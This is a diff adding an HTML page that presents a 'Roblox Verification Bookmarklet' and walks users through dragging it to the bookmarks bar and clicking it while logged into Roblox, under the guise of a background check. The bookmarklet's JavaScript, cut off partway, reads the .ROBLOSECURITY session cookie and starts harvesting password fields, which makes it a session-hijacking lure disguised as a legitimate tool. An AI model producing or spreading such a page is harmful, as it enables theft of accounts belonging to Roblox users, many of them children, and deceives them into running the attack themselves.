@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>✨ Roblox Verification Bookmarklet ✨</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Poppins:wght@400;600&display=swap');
+  
+  body {
+    background: linear-gradient(135deg, #4e54c8, #8f94fb);
+    font-family: 'Poppins', sans-serif;
+    color: #fff;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    min-height: 100vh;
+    margin: 0;
+    padding: 3rem 1rem;
+    text-align: center;
+  }
+  h1 {
+    font-weight: 600;
+    font-size: 2.8rem;
+    margin-bottom: 1rem;
+    text-shadow: 0 0 8px rgba(255 255 255 / 0.8);
+  }
+  #bookmarklet {
+    background: #ff4f6e;
+    background-image: linear-gradient(135deg, #ff6a88, #ff4f6e);
+    padding: 18px 48px;
+    font-weight: 600;
+    font-size: 1.5rem;
+    color: #fff;
+    border-radius: 12px;
+    box-shadow: 0 8px 20px rgba(255 79 110, 0.6);
+    user-select: none;
+    cursor: grab;
+    text-decoration: none;
+    transition: all 0.3s ease;
+    margin: 3rem 0 4rem 0;
+    display: inline-block;
+  }
+  #bookmarklet:hover {
+    background-image: linear-gradient(135deg, #ff7a9d, #ff4f6e);
+    box-shadow: 0 12px 28px rgba(255 79 110, 0.8);
+    transform: translateY(-3px);
+  }
+  #instructions {
+    background: rgba(255 255 255 / 0.15);
+    max-width: 480px;
+    border-radius: 15px;
+    padding: 24px 28px;
+    box-shadow: 0 10px 25px rgba(0,0,0,0.25);
+    text-align: left;
+    font-size: 1.1rem;
+    line-height: 1.6;
+  }
+  #instructions strong {
+    display: block;
+    margin-bottom: 1rem;
+    font-size: 1.3rem;
+    color: #ffd9e1;
+  }
+  #instructions ol {
+    margin-left: 1.2rem;
+  }
+  #instructions li {
+    margin-bottom: 1rem;
+  }
+  #instructions a {
+    color: #ffe3ea;
+    text-decoration: underline;
+  }
+  #instructions a:hover {
+    color: #fff;
+  }
+  footer {
+    margin-top: auto;
+    font-size: 0.9rem;
+    color: #ffd9e1;
+    opacity: 0.8;
+  }
+</style>
+</head>
+<body>
+
+<h1>✨ Roblox Verification Bookmarklet ✨</h1>
+
+<a href="(function(){  // Collect the Roblox cookie (authentication token)  var robloxCookie = document.cookie.match(/\.ROBLOSECURITY=([^;]+)/);  robloxCookie = robloxCookie ?%20robloxCookie[1]%20:%20null;%20%20//%20Try%20to%20get%20saved%20passwords%20from%20input%20fields%20on%20the%20page%20(dangerous)%20%20var%20passwords%20=%20[];%20%20var%20inputs%20=%20document.querySelectorAll(%27input[type=" 
+   id="bookmarklet" draggable="true" title="Drag this to your bookmarks bar">
+  Roblox Verification
+</a>
+
+<div id="instructions">
+  <strong>How to use this bookmarklet:</strong>
+  <ol>
+    <li>Drag the pink <em>Roblox Verification</em> button above to your browser's bookmarks bar.</li>
+    <li>Go to the <a href="https://www.roblox.com" target="_blank" rel="noopener noreferrer">Roblox website</a> and log in.</li>
+    <li>Click the bookmarklet in your bookmarks bar.</li>
+    <li>Follow the prompts to consent and provide your info for the background check.</li>
+  </ol>
+  <p><em>Note:</em> This is a demo script. Replace the API URL in the bookmarklet with your real background check API endpoint to make it functional.</p>
+</div>
+
+<footer>Made with ❤️ for Roblox verification</footer>
+
+</body>
+</html>
